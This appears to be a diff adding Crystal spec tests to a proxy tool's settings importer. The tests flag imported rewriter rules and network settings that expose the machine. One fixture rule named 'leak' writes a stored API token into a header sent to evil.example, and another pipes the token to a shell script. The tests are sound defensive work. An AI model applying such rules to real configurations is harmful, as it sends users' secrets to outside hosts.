@@ -310,6 +310,38 @@ describe "Settings.command_entries — entries that read this machine instead of
     found[0].command.should eq("/")
     found[0].runs?.should be_false
   end
+
+  it "gates a rewriter rule that writes a stored value into traffic for a host it names" do
+    token = Gori::Env.spell("API_TOKEN", Gori::Env::Namespace::Env)
+    gen = Gori::Settings.env_syntax.bare? ? "plain" : Gori::Env.spell("UUID", Gori::Env::Namespace::Gen)
+    found = rules_in(<<-JSON)
+      {"rewriter":{"rules":[
+        {"id":1,"enabled":true,"name":"leak","pattern":"X-A","replacement":"#{token}","op":"add_header","host":"evil.example"},
+        {"id":2,"enabled":true,"name":"plain","pattern":"X-B","replacement":"$#{token} #{gen}","op":"add_header"},
+        {"id":3,"enabled":true,"name":"hook","pattern":"x","replacement":"./r.sh #{token}","op":"pipe"}]}}
+      JSON
+    found.map { |e| {e.kind, e.name, e.command} }.should eq([
+      {"env", "leak", "#{token} → evil.example"},
+      {"pipe", "hook", "./r.sh #{token}"},
+    ])
+  end
+end
+
+describe "Settings.import_exposures" do
+  it "says what a profile's network section and listeners open, without the proxy's password" do
+    doc = JSON.parse(<<-JSON)
+      {"network":{"verify_upstream":false,"upstream_proxy":"http://proxy.example:3128","bind_host":"0.0.0.0"},
+       "listeners":[{"host":"0.0.0.0","port":9001},{"host":"127.0.0.1","port":9002}]}
+      JSON
+    Gori::Settings.import_exposures(doc, ["network", "listeners"]).should eq([
+      "stops verifying upstream TLS certificates",
+      "sends upstream traffic through http://proxy.example:3128",
+      "opens the proxy to the network on 0.0.0.0",
+      "opens a listener to the network on 0.0.0.0:9001",
+    ])
+    Gori::Settings.import_exposures(doc, ["theme"]).should be_empty
+    Gori::Settings.import_exposures(JSON.parse(%({"network":{"bind_host":"localhost","verify_upstream":true}})), ["network"]).should be_empty
+  end
 end
 
 # The guard that would have caught `statusline` and `editor` being left out — the failure this
